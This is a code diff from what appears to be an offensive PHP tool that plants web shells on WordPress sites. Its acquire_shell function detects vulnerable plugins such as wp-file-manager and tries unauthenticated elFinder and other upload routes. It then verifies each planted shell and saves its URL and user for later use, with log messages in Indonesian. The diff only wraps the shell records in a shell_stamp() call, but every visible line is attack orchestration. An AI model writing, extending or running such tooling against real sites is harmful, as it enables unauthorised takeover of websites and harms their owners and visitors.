@@ -24,7 +24,7 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
         info('wp-file-manager terdeteksi' . (!empty($wfm['version']) ? ' v' . $wfm['version'] : '') . ' -> coba jalur elFinder (unauth)...');
         $url = try_elfinder($h, $uploadsUrl, $shellName);
         if ($url && verify_shell($h, $url)) {
-            $shell = ['url' => $url, 'type' => 'elfinder (wp-file-manager)', 'user' => null];
+            $shell = shell_stamp(['url' => $url, 'type' => 'elfinder (wp-file-manager)', 'user' => null]);
             save_state($h->base, ['shell' => $shell]);
             return $shell;
         }
@@ -91,7 +91,7 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
         info($m['slug'] . $ver . ' terdeteksi -> coba ' . $m['type'] . ' (unauth)...');
         $url = $m['fn']();
         if ($url && verify_shell($h, $url)) {
-            $shell = ['url' => $url, 'type' => $m['type'], 'user' => null];
+            $shell = shell_stamp(['url' => $url, 'type' => $m['type'], 'user' => null]);
             save_state($h->base, ['shell' => $shell]);
             return $shell;
         }
@@ -164,7 +164,7 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
                 info("strategi: $label");
                 $url = $fn();
                 if ($url && verify_shell($h, $url)) {
-                    $shell = ['url' => $url, 'type' => $label . $src, 'user' => $u];
+                    $shell = shell_stamp(['url' => $url, 'type' => $label . $src, 'user' => $u]);
                     save_state($h->base, ['shell' => $shell]);
                     return $shell;
                 }
